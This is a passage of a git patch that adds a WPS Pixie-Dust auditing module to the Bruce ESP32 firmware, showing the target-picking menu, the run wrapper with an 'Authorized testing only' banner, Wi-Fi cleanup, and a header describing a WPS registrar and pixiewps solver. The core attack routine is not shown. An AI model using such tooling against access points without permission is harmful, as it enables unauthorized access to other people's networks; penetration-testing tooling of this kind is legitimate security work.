++    options.push_back(Option("Back", []() { s_tgt.ssid[0] = 0; }));
++
++    s_tgt.ssid[0] = 0;
++    loopOptions(options, MENU_TYPE_SUBMENU, "Pick a target (WPS)");
++    if (s_tgt.ssid[0] == 0) return; // Back, or nothing chosen
++
++    runAttack();
++}
++
++void wpsPixieRun() {
++    if (!s_cryptoOk) {
++        s_cryptoOk = wps_crypto_init() && wps_crypto_selftest();
++        if (!s_cryptoOk) {
++            displayError("Crypto self-test failed", true);
++            return;
++        }
++    }
++
++    displayRedStripe("Authorized testing only", TFT_WHITE, TFT_RED);
++    vTaskDelay(900 / portTICK_PERIOD_MS);
++
++    selectTargetAndRun();
++
++    // Leave Wi-Fi the way other Bruce attacks do: off, so the next feature starts clean.
++    esp_wifi_set_promiscuous(false);
++    esp_wifi_set_promiscuous_rx_cb(nullptr);
++    wifiDisconnect();
++    WiFi.mode(WIFI_OFF);
++}
++#endif
+diff --git a/src/modules/wifi/wps_pixie.h b/src/modules/wifi/wps_pixie.h
+new file mode 100644
+index 00000000..61df73bf
+--- /dev/null
++++ b/src/modules/wifi/wps_pixie.h
+@@ -0,0 +1,12 @@
++// EmbedLink: WPS Pixie-Dust auditor (ported from the standalone pixielab firmware into Bruce).
++// A from-scratch WPS external-registrar + the pixiewps solver, run on Bruce's own Wi-Fi radio.
++// Authorized testing only, against access points you own or have written permission to test.
++#ifndef __WPS_PIXIE_H__
++#define __WPS_PIXIE_H__
++#ifdef EMBEDLINK
++
++// Entry point for the "Pixie" main-menu item: scan, pick a target, run the audit, show the result.
++void wpsPixieRun();
++
++#endif
++#endif
+-- 
+2.56.1
+
